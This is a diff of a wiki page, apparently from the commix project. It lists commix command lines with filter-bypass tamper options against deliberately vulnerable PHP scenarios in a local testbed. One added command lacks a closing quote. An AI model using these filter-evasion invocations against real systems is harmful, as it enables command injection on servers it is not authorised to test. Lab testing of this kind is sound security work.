@@ -1,39 +1,41 @@
-**Vulnerable filter: [lax_domain_name.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/lax_domain_name.php)**
+**_Note: The following filters bypasses are based on [dockerized version](https://hub.docker.com/repository/docker/commixproject/commix-testbed) of Commix-testbed._**
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/lax_domain_name.php" --data="addr=123" --prefix="a.b.c" --suffix="d.e.f"`
+1. *Vulnerable filter: [lax_domain_name.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/lax_domain_name.php)*
 
-**Vulnerable filter: [no_space.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/lax_domain_name.php" --data="addr=123" --prefix="a.b.c" --suffix="d.e.f"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_space.php" --data="addr=123" --tamper="space2ifs"`
+2. *Vulnerable filter: [no_space.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space.php)*
 
-**Vulnerable filter: [no_space_no_colon_no_pipe_no_ampersand.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_space.php" --data="addr=123" --tamper="space2ifs"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand.php" --data="addr=123" --tamper="space2ifs"`
+3. *Vulnerable filter: [no_space_no_colon_no_pipe_no_ampersand.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand.php)*
 
-**Vulnerable filter: [no_space_no_colon_no_pipe_no_ampersand_no_dollar.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand_no_dollar.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_colon_no_pipe_no_ampersand_no_dollar.php" --data="addr=123" --technique=f --web-root="/var/www/commix-testbed.com/public_html/" --tamper="space2htab`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand_no_dollar.php" --data="addr=123" --tamper="space2htab"`
+4. *Vulnerable filter: [no_space_no_colon_no_pipe_no_ampersand_no_dollar.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand_no_dollar.php)*
 
-**Vulnerable filter: [no_colon_no_pipe_no_ampersand_no_dollar.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_colon_no_pipe_no_ampersand_no_dollar.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_space_no_colon_no_pipe_no_ampersand_no_dollar.php" --data="addr=123" --technique=f --web-root="/var/www/commix-testbed.com/public_html/" --tamper="space2htab"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_colon_no_pipe_no_ampersand_no_dollar.php" --data="addr=123"`
+5. *Vulnerable filter: [no_colon_no_pipe_no_ampersand_no_dollar.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_colon_no_pipe_no_ampersand_no_dollar.php)*
 
-**Vulnerable filter: [no_white_chars.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_colon_no_pipe_no_ampersand_no_dollar.php" --data="addr=123"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_white_chars.php" --data="addr=123" --tamper="space2ifs"`
+6. *Vulnerable filter: [no_white_chars.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars.php)*
 
-**Vulnerable filter: [no_white_chars_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_start_alphanum.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_white_chars.php" --data="addr=123" --tamper="space2ifs"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_white_chars_start_alphanum.php" --data="addr=123" --tamper="space2ifs" --prefix="abc"`
+7. *Vulnerable filter: [no_white_chars_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_start_alphanum.php)*
 
-**Vulnerable filter: [no_white_chars_stop_alnum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_stop_alnum.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_white_chars_start_alphanum.php" --data="addr=123" --tamper="space2ifs" --prefix="abc"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/no_white_chars_stop_alnum.php" --data="addr=123" --tamper="space2ifs"`
+8. *Vulnerable filter: [no_white_chars_stop_alnum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/no_white_chars_stop_alnum.php)*
 
-**Vulnerable filter: [simple_stop_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_stop_alphanum.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/no_white_chars_stop_alnum.php" --data="addr=123" --tamper="space2ifs"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/simple_stop_alphanum.php" --data="addr=123" --prefix="abc"`
+9. *Vulnerable filter: [simple_stop_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_stop_alphanum.php)*
 
-**Vulnerable filter: [simple_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_start_alphanum.php)**
+`python commix.py --url="http://127.0.0.1/scenarios/filters/simple_stop_alphanum.php" --data="addr=123" --prefix="abc"`
 
-`python commix.py --url="http://192.168.2.11/commix-testbed/scenarios/filters/simple_start_alphanum.php" --data="addr=123"`
+10. *Vulnerable filter: [simple_start_alphanum.php](https://github.com/stasinopoulos/commix-testbed/blob/master/scenarios/filters/simple_start_alphanum.php)*
+
+`python commix.py --url="http://127.0.0.1/scenarios/filters/simple_start_alphanum.php" --data="addr=123"`
